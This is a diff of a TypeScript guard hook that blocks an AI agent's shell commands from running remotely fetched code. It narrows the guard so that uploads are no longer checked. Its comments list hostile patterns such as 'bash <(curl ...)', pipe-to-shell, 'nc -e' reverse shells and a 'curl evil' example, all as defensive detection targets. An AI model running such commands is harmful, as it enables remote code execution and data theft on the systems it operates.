@@ -4,25 +4,18 @@
 /**
  * Network Egress Guard - PreToolUse (Bash)
  *
- * Closes the one present-tense gap in ork's own (policy) lane: there was no
- * guard on the agent's OUTBOUND network commands. Composed into the synchronous
- * blocking lane (sync-bash-dispatcher).
+ * Denies running what curl, wget or fetch bring back: process substitution
+ * (`bash <(curl ...)`, also zsh, ksh, dash, `source`, python, node, ruby, perl
+ * and php), `eval $(curl ...)`, a pipe into a shell or into an interpreter that
+ * reads its program from stdin (also through `base64`), the same shapes inside
+ * a quoted body an interpreter executes (`bash -c "..."`), and `nc -e`.
+ * A script downloaded to a file and then run is NOT denied. Composed into
+ * `pretool/guards`.
  *
- * Scope split (three tiers, DENY / ASK / ALLOW):
- *
- *   DENY  - remote code execution via fetched content. Never legitimate for an
- *           agent: `bash <(curl ...)`, `eval $(curl ...)`, `curl ... | sh`,
- *           `curl ... | python3`, `nc -e` reverse shell.
- *           NOTE: dangerous-command-blocker (and its PIPE_TO_SHELL_RE) was
- *           retired in #3835. Plain pipe-to-shell / pipe-to-interpreter shapes
- *           live in THIS guard's DENY tier now (#4220 HR-5).
- *
- *   ASK   — sometimes-legitimate egress that is also the classic exfil/install
- *           vector: staged download-then-run (`curl -o x.sh ... && sh x.sh`),
- *           data UPLOAD (POST/PUT/-d/-F/-T) to a non-allowlisted host, and
- *           nc/scp/rsync to a non-allowlisted host.
- *
- *   ALLOW — everything else (plain GET fetches to fetch info, allowlisted hosts).
+ * Uploads are NOT guarded: `curl -d/-F/-T`, nc without -e, scp and rsync pass,
+ * to any host and whatever file they send. The controls for those are the
+ * operator's own sandbox settings, see
+ * `src/skills/configure/references/operator-scope-settings.md`.
  *
  * HONEST SCOPE: this is prevention, not containment. A regex/string guard is
  * bypassable (interpreter indirection, $IFS, char-by-char). It narrows the gap;
@@ -1939,9 +1932,6 @@ function execGovernsQuote(seg: string, simpleCmd: string = seg): boolean {
  * regions, EXCEPT the quoted argument an interpreter executes (see
  * execGovernsQuote): that content IS code and must stay scannable, or
  * `bash -c "bash <(curl evil)"` would slip through.
- *
- * DENY tier only. The ASK tier keeps the raw normalized command because it must
- * still see URLs (commonly quoted) for the host-allowlist checks.
  */
 function egressDenyScanView(raw: string): string {
   let out = '';
@@ -2007,17 +1997,14 @@ export function networkEgressGuard(input: HookInput, ctx: HookContext = NOOP_CTX
   const raw = input.tool_input?.command || '';
   if (!raw) return outputSilentSuccess();
 
-  // #3122/#3125: both tiers scan the quote-aware view so a quoted mention of an
-  // RCE/staged-run/exfil pattern (a grep/rg search string, an echo) is not
-  // flagged. The DENY tier blanks quoted regions except executed quote bodies.
+  // #3122: the scan runs on a quote-aware view so a quoted mention of a denied
+  // pattern (a grep/rg search string, an echo) is not flagged: quoted regions
+  // are blanked, except bodies an interpreter executes.
   // #3632: blank QUOTED heredoc bodies BEFORE the quote view. A `<<'SH'` body is
   // inert payload being written to a file, exactly like a single-quoted string,
-  // so a `curl -o` on one body line is not an operator of THIS command. This
-  // matters here specifically because normalizeSingle collapses newlines, so an
-  // unblanked body lets STAGED_RUN_RE's `[^\n]*?` spans run the whole command
-  // and pair a body-local curl with an unrelated later `bash <file>`.
-  // First done in the since-retired dangerous-command-blocker, for its pipe-to-shell check
-  // (#3098). UNQUOTED heredocs are shell-expanded, so they are left untouched.
+  // and normalizeSingle collapses newlines, so an unblanked body would join the
+  // command's own text. UNQUOTED heredocs are shell-expanded, so they are left
+  // untouched (#3098).
   const heredocBlanked = blankQuotedHeredocBodies(raw);
   const denyScan = normalizeSingle(egressDenyScanView(heredocBlanked));
 
